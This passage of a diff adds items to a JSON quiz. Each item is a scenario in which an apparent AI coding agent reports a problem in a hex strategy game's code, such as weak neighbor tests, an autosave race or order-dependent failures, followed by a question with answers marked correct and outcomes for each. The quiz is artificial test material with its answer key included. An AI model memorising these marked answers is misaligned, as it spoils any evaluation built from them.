+          "outcome": "The hashes agree on the next turn. #318 closes, and the netcode stops reporting a game that was fine."
+        },
+        {
+          "id": "b",
+          "text": "Resend the host's full state to B each turn until the hashes agree",
+          "correct": false,
+          "outcome": "The host uploads 6 MB a turn, B loads it through loadSave() each time, and the hashes still differ."
+        },
+        {
+          "id": "c",
+          "text": "Ignore hash mismatches for a few turns after a rejoin",
+          "correct": false,
+          "outcome": "Three quiet turns, then the check resumes and fails again. Key order does not wear off."
+        }
+      ],
+      "explanation": "A field-by-field compare finds the two states equal; only the JSON text differs, because key order comes from how each object was built. A hash of that text calls equal states different. Hash a canonical form."
+    },
+    {
+      "id": "agent-right-own-weak-tests",
+      "topic": "Neighbor tests at 100% coverage",
+      "difficulty": 1,
+      "tier": 0,
+      "agent": "Before you merge hex.ts, sorry, I need to own something. Coverage is 100%, but my 12 neighbor tests only check that neighbors() returns 6 items. To check them, I broke two of the six direction vectors on purpose:\n\n  - [+1, -1], [0, -1]\n  + [+1, +1], [0, +1]\n  Tests  12 passed (12)\n\nSo they can't catch a wrong neighbor. I'd like 30 minutes to make each test check the actual coordinates before this merges.",
+      "question": "Do you merge hex.ts now?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Merge it; 12 green tests at 100% coverage are plenty for a prototype",
+          "correct": false,
+          "outcome": "Weeks later, settlers step to (+1, +1), two hexes away. All 12 tests still count to six, every time."
+        },
+        {
+          "id": "b",
+          "text": "Hold the merge for the 30 minutes, so each test checks real coordinates",
+          "correct": true,
+          "outcome": "The new tests catch a typo in the west direction before lunch. hex.ts merges right."
+        }
+      ],
+      "explanation": "Two broken direction vectors and every test still passed, so the tests check the count, not the neighbors. Coverage says only that the lines ran. Thirty minutes buys tests that can fail."
+    },
+    {
+      "id": "agent-right-autosave-race",
+      "topic": "A flaky save/load test",
+      "difficulty": 2,
+      "tier": 4,
+      "agent": "Found the flaky 'save then load restores the turn' test, and it isn't slow CI. Every failing run looks like this:\n\n  loaded units at turn 12, cities at turn 13\n\nsaveGame() awaits idb.put('units') and then idb.put('cities'), and endTurn() can run between the two awaits. I reproduced it in the beta build by clicking End Turn during an autosave: the save mixed two turns, and loading it crashed. I'd snapshot the state synchronously at the start of saveGame() and write only that.",
+      "question": "What do you do about the flaky save test?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Retry it twice on failure; it passes on the retry, so the save code is fine",
+          "correct": false,
+          "outcome": "CI goes green on the second try. A tester's autosave mixes turns 40 and 41 and never loads again."
+        },
+        {
+          "id": "b",
+          "text": "Snapshot the state when saveGame() starts and write only that snapshot",
+          "correct": true,
+          "outcome": "Each save holds a single turn, whatever the player clicks. The test stops flaking because the bug is gone."
+        },
+        {
+          "id": "c",
+          "text": "Skip it on CI and run it by hand before each beta build",
+          "correct": false,
+          "outcome": "The test runs by hand twice, then never. Autosaves keep mixing turns, now with nobody watching."
+        }
+      ],
+      "explanation": "The failure shows units and cities from different turns, the same mixed save the agent made in the beta by clicking during an autosave. The test is reporting a real race, and writing one snapshot removes it."
+    },
+    {
+      "id": "agent-right-order-test-real",
+      "topic": "A test that fails 1 run in 4",
+      "difficulty": 3,
+      "tier": 3,
+      "agent": "You asked me to delete 'trade route pays 12 gold' since it fails about 1 run in 4. It isn't random. Our vitest config has isolate: false and shuffled file order, and it fails exactly when it runs after 'capturing a city':\n\n  expected 12, received 11\n\ncaptureCity() leaves the old owner's route in the module-level tradeCache. That happens in the game too: I captured a city, ended the turn, and the new owner got 11 gold, not 12. I'd clear the cache in captureCity() and keep the test.",
+      "question": "What do you do with the trade route test?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Delete it as asked; a test that depends on run order is a broken test",
+          "correct": false,
+          "outcome": "CI goes green. Every captured city pays its new owner a gold short per route, and no test notices."
+        },
+        {
+          "id": "b",
+          "text": "Turn isolate back on, so files stop sharing module state",
+          "correct": false,
+          "outcome": "The test passes every run in a fresh module. The live game, which has only one module, still pays 11."
+        },
+        {
+          "id": "c",
+          "text": "Clear tradeCache in captureCity() and keep the test as it is",
+          "correct": true,
+          "outcome": "captureCity clears the cache, the new owner gets 12 gold, and the test passes in any order."
+        }
+      ],
+      "explanation": "The failure follows one test order, and the same 11 gold shows up in a real game after a capture. The order exposed shared state that the game shares too. Isolation would hide the bug, not fix it."
+    },
+    {
+      "id": "agent-right-coverage-drop",
+      "topic": "Coverage drop after a deletion",
+      "difficulty": 3,
+      "tier": 1,
+      "agent": "Deleted 400 lines of dead code! render/legacyHex.ts was imported by nothing (grep finds 0 imports outside its own test). The coverage bot is not happy about it, 91.0% -> 89.2%, but that is the deletion, not lost tests:\n\n  before  2,356 lines  2,144 covered  212 uncovered\n  after   1,956 lines  1,744 covered  212 uncovered\n\nThe deleted file was fully covered by its own old tests, and no remaining line lost a test. I'd merge it as is.",
+      "question": "Coverage fell 1.8 points. What do you tell the agent?",
+      "options": [
+        {
+          "id": "a",
+          "text": "Merge it; the 212 uncovered lines are the same before and after",
+          "correct": true,
+          "outcome": "The PR merges at 89.2%, with 212 uncovered lines before and after. The dead renderer is gone."
+        },
+        {
+          "id": "b",
+          "text": "Merge it, and make 91% a hard CI gate so coverage can't slip again",
+          "correct": false,
+          "outcome": "The gate's first catch is the next dead-code cleanup, which it blocks. The dead code stays, fully covered."
+        },
+        {
+          "id": "c",
+          "text": "Keep legacyHex.ts until new tests make up its covered lines",
+          "correct": false,
+          "outcome": "400 lines of dead renderer stay to prop up a percentage. A bug in them gets fixed, for nobody."
+        }
+      ],
+      "explanation": "212 lines were uncovered before and after; the ratio fell only because 400 covered lines with no callers left the total. Nothing lost a test. A gate on that ratio would block every cleanup like this one."
+    }
+  ]
+}
